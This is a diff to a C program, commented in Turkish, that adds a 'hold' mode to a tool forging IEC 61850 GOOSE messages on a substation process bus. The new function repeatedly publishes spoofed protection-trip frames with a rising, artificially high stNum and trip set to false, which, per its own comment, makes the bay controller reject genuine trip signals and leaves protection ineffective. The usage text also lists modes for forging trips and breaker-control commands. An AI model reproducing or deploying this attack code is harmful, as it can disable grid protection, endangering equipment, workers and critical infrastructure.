@@ -239,15 +239,50 @@ static void attack_ctrl(const char *iface, int count, int value, int period_ms) 
 }
 
 /* -------------------------------------------------------------------------
+ * MEŞRU YAYINI SUSTURMA (High-stNum hold) — IED2_PROT/LLN0$GO$Trip
+ * Yuksek stNum ile trip=0 yayinlar. Abone (BCU) daha dusuk stNum'lu
+ * mesru trip=1 cercevelerini artik kabul etmez -> koruma etkisiz.
+ * ---------------------------------------------------------------------- */
+static void attack_hold(const char *iface, int count, int period_ms) {
+  GoosePublisher pub = make_spoof_publisher(iface, APPID_PROT_TRIP, MC_TRIP,
+                                            GOCB_TRIP, DS_TRIP);
+  if (!pub)
+    return;
+
+  printf("[SALDIRI] High-stNum HOLD: Trip=0, stNum=%lu'den basliyor (AppID:0x%04X)\n",
+         stNum, APPID_PROT_TRIP);
+
+  for (int i = 0; (count == 0 || i < count) && running; i++) {
+    LinkedList ds = LinkedList_create();
+    LinkedList_add(ds, MmsValue_newBoolean(0)); /* trip_F1 = FALSE */
+    LinkedList_add(ds, MmsValue_newBoolean(0)); /* trip_F2 = FALSE */
+    LinkedList_add(ds, MmsValue_newBoolean(0)); /* bfpActive = FALSE */
+
+    GoosePublisher_setStNum(pub, stNum++);
+    int rc = GoosePublisher_publish(pub, ds);
+    LinkedList_destroyDeep(ds, (LinkedListValueDeleteFunction)MmsValue_delete);
+
+    frame_count++;
+    log_attack("hold", APPID_PROT_TRIP, (uint32_t)(stNum - 1), 0, rc >= 0);
+
+    if (period_ms > 0)
+      usleep((useconds_t)period_ms * 1000);
+  }
+
+  GoosePublisher_destroy(pub);
+}
+
+/* -------------------------------------------------------------------------
  * KULLANIM
  * ---------------------------------------------------------------------- */
 static void usage(const char *prog) {
   printf("Kullanim: %s [secenekler]\n\n", prog);
   printf("  -i <iface>   Process Bus arayuzu (varsayilan: eth0)\n");
-  printf("  -m <mod>     trip | bfp | ctrl | all   (varsayilan: trip)\n");
+  printf("  -m <mod>     trip | bfp | ctrl | hold | all   (varsayilan: trip)\n");
   printf("  -c <adet>    Gonderilecek cerceve sayisi, 0 = sonsuz (varsayilan: 0)\n");
   printf("  -p <ms>      Cerceveler arasi bekleme, ms (varsayilan: 50)\n");
   printf("  -v <0|1>     ctrl modunda deger: 0=AC, 1=KAPAT (varsayilan: 0)\n");
+printf("  -n <stNum>   Baslangic stNum (varsayilan: 1000, hold icin yuksek verin)\n");
   printf("  -h           Bu yardimi goster\n\n");
   printf("Ornek: %s -m trip -c 10 -p 20\n", prog);
 }
@@ -263,13 +298,14 @@ int main(int argc, char **argv) {
   int ctrl_value = 0;
 
   int opt;
-  while ((opt = getopt(argc, argv, "i:m:c:p:v:h")) != -1) {
+  while ((opt = getopt(argc, argv, "i:m:c:p:v:n:h")) != -1) {
     switch (opt) {
     case 'i': iface = optarg; break;
     case 'm': mode = optarg; break;
     case 'c': count = atoi(optarg); break;
     case 'p': period_ms = atoi(optarg); break;
     case 'v': ctrl_value = atoi(optarg); break;
+    case 'n': stNum = strtoul(optarg, NULL, 10); break;
     case 'h': usage(argv[0]); return 0;
     default: usage(argv[0]); return 1;
     }
@@ -294,6 +330,8 @@ int main(int argc, char **argv) {
     attack_bfp(iface, count, period_ms);
   } else if (strcmp(mode, "ctrl") == 0) {
     attack_ctrl(iface, count, ctrl_value, period_ms);
+  } else if (strcmp(mode, "hold") == 0) {
+    attack_hold(iface, count, period_ms);
   } else if (strcmp(mode, "all") == 0) {
     attack_bfp(iface, count, period_ms);
     if (running) attack_trip(iface, count, period_ms);
